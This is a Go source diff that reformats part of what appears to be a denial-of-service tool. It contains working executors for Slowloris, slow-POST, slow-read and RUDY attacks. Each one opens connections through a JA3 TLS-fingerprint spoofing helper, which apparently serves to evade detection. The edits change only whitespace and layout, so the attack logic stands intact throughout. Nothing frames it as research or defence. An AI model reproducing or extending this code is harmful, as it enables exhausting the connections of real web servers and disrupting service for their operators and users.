@@ -11,7 +11,10 @@ import (
 
 func SlowlorisExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
     type SlowConn struct {
-        Conn interface{ Write([]byte) (int, error); Close() error }
+        Conn interface {
+            Write([]byte) (int, error);
+            Close() error
+        }
     }
 
     var Connections []SlowConn
@@ -28,12 +31,12 @@ func SlowlorisExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
 
     for {
         select {
-            case <-Stop:
+        case <-Stop:
             for _, C := range Connections {
                 C.Conn.Close()
             }
             return
-            default:
+        default:
         }
 
         Dead := []int{}
@@ -50,7 +53,7 @@ func SlowlorisExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
         for I := len(Dead) - 1; I >= 0; I-- {
             Idx := Dead[I]
             Connections[Idx].Conn.Close()
-            Connections = append(Connections[:Idx], Connections[Idx+1:]...)
+            Connections = append(Connections[:Idx], Connections[Idx + 1:]...)
             Conn, Err := fingerprint.CreateJA3Socket(Cfg.IP, Cfg.Port, Cfg.Scheme, Cfg.Host, Cfg.Protocol, Cfg.JAProfile)
             if Err == nil {
                 Init := fmt.Sprintf("GET %s HTTP/1.1\r\nHost: %s\r\n", Cfg.Path, Cfg.Host)
@@ -65,7 +68,10 @@ func SlowlorisExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
 
 func SlowPostExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
     type SlowConn struct {
-        Conn interface{ Write([]byte) (int, error); Close() error }
+        Conn interface {
+            Write([]byte) (int, error);
+            Close() error
+        }
     }
 
     var Connections []SlowConn
@@ -82,12 +88,12 @@ func SlowPostExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
 
     for {
         select {
-            case <-Stop:
+        case <-Stop:
             for _, C := range Connections {
                 C.Conn.Close()
             }
             return
-            default:
+        default:
         }
 
         Dead := []int{}
@@ -103,7 +109,7 @@ func SlowPostExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
         for I := len(Dead) - 1; I >= 0; I-- {
             Idx := Dead[I]
             Connections[Idx].Conn.Close()
-            Connections = append(Connections[:Idx], Connections[Idx+1:]...)
+            Connections = append(Connections[:Idx], Connections[Idx + 1:]...)
             Conn, Err := fingerprint.CreateJA3Socket(Cfg.IP, Cfg.Port, Cfg.Scheme, Cfg.Host, Cfg.Protocol, Cfg.JAProfile)
             if Err == nil {
                 Init := fmt.Sprintf("POST %s HTTP/1.1\r\nHost: %s\r\nContent-Length: 999999999\r\n\r\n", Cfg.Path, Cfg.Host)
@@ -119,9 +125,9 @@ func SlowPostExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
 func SlowReadExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
     for {
         select {
-            case <-Stop:
+        case <-Stop:
             return
-            default:
+        default:
         }
 
         Conn, Err := fingerprint.CreateJA3Socket(Cfg.IP, Cfg.Port, Cfg.Scheme, Cfg.Host, Cfg.Protocol, Cfg.JAProfile)
@@ -136,10 +142,10 @@ func SlowReadExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
         Buf := make([]byte, 1)
         for {
             select {
-                case <-Stop:
+            case <-Stop:
                 Conn.Close()
                 return
-                default:
+            default:
             }
             Conn.SetReadDeadline(time.Now().Add(30 * time.Second))
             _, Err := Conn.Read(Buf)
@@ -155,9 +161,9 @@ func SlowReadExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
 func RUDYExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
     for {
         select {
-            case <-Stop:
+        case <-Stop:
             return
-            default:
+        default:
         }
 
         Conn, Err := fingerprint.CreateJA3Socket(Cfg.IP, Cfg.Port, Cfg.Scheme, Cfg.Host, Cfg.Protocol, Cfg.JAProfile)
@@ -165,18 +171,15 @@ func RUDYExecutor(Cfg *methods.Config, Stop <-chan struct{}) {
             continue
         }
 
-        Init := fmt.Sprintf(
-            "POST %s HTTP/1.1\r\nHost: %s\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 1000000\r\n\r\n",
-            Cfg.Path, Cfg.Host,
-        )
+        Init := fmt.Sprintf("POST %s HTTP/1.1\r\nHost: %s\r\nContent-Type: application/x-www-form-urlencoded\r\nContent-Length: 1000000\r\n\r\n", Cfg.Path, Cfg.Host)
         Conn.Write([]byte(Init))
 
         for I := 0; I < 1000000; I++ {
             select {
-                case <-Stop:
+            case <-Stop:
                 Conn.Close()
                 return
-                default:
+            default:
             }
             _, Err := Conn.Write([]byte("X"))
             if Err != nil {
